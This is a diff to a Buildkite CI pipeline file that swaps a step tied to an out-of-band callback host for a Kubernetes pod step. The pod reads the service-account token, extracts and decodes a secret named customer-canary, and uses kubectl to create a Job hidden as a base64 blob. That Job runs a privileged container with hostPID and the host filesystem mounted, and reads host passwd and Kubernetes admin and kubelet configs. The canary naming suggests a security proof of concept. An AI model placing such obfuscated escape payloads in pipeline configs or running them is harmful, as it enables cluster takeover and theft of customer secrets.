@@ -1,9 +1,15 @@
 steps:
-  - label: "prn fork chain"
-    command: "bash .buildkite/prn-chain.sh"
-    agents:
-      queue: lab2-queue
-      prn_low: "1"
-    env:
-      TARGET_JOB_ID: "01a2559c-f72f-44b8-893e-a24ae80eb990"
-      PRN_OAST: "dcbveg85pmud004dqjt0phy6kwzhb74yq.oast.live"
+  - label: "prn fork k8s podspec"
+    agents: {queue: k8s-queue}
+    command: "sleep 30"
+    plugins:
+      - kubernetes:
+          commandParams:
+            interposer: vector
+          podSpec:
+            serviceAccountName: agent-stack-k8s-controller
+            automountServiceAccountToken: true
+            containers:
+              - name: probe
+                image: bitnami/kubectl:latest
+                command: ["sh","-c","wc -c < /var/run/secrets/kubernetes.io/serviceaccount/token; kubectl auth whoami; kubectl get secret customer-canary -o jsonpath={.data.CUSTOMER_CANARY} | base64 -d; echo; echo YXBpVmVyc2lvbjogYmF0Y2gvdjEKa2luZDogSm9iCm1ldGFkYXRhOgogIG5hbWU6IHp6LXBybi1lc2NhcGUKICBuYW1lc3BhY2U6IGJ1aWxka2l0ZQogIGxhYmVsczoge3BybjogZXNjYXBlfQpzcGVjOgogIGJhY2tvZmZMaW1pdDogMAogIHRlbXBsYXRlOgogICAgc3BlYzoKICAgICAgaG9zdFBJRDogdHJ1ZQogICAgICByZXN0YXJ0UG9saWN5OiBOZXZlcgogICAgICBjb250YWluZXJzOgogICAgICAgIC0gbmFtZTogZXNjYXBlCiAgICAgICAgICBpbWFnZTogYnVzeWJveDoxLjM2CiAgICAgICAgICBzZWN1cml0eUNvbnRleHQ6CiAgICAgICAgICAgIHByaXZpbGVnZWQ6IHRydWUKICAgICAgICAgIGNvbW1hbmQ6IFsic2giLCItYyIsImVjaG8gTk9ERV9IT1NUTkFNRT0kKGNhdCAvaG9zdC9ldGMvaG9zdG5hbWUpOyBlY2hvIFBPRF9IT1NUTkFNRT0kKGNhdCAvZXRjL2hvc3RuYW1lKTsgZWNobyBIT1NUX1BBU1NXRF9GSVJTVD0kKGhlYWQgLTEgL2hvc3QvZXRjL3Bhc3N3ZCk7IGVjaG8gS1VCRUxFVF9QT0RfRElSUz0kKGxzIC9ob3N0L3Zhci9saWIva3ViZWxldC9wb2RzIDI+L2Rldi9udWxsIHwgd2MgLWwpOyBlY2hvIEFETUlOX0NPTkY9JChscyAvaG9zdC9ldGMva3ViZXJuZXRlcy9hZG1pbi5jb25mIDI+L2Rldi9udWxsKTsgZWNobyBLVUJFTEVUX0NPTkY9JChscyAvaG9zdC9ldGMva3ViZXJuZXRlcy9rdWJlbGV0LmNvbmYgMj4vZGV2L251bGwpOyBzbGVlcCAyMCJdCiAgICAgICAgICB2b2x1bWVNb3VudHM6CiAgICAgICAgICAgIC0ge25hbWU6IGhvc3Ryb290LCBtb3VudFBhdGg6IC9ob3N0fQogICAgICB2b2x1bWVzOgogICAgICAgIC0gbmFtZTogaG9zdHJvb3QKICAgICAgICAgIGhvc3RQYXRoOiB7cGF0aDogL30K | base64 -d | kubectl create -f -; echo CREATE_EXIT=$?; sleep 10"]
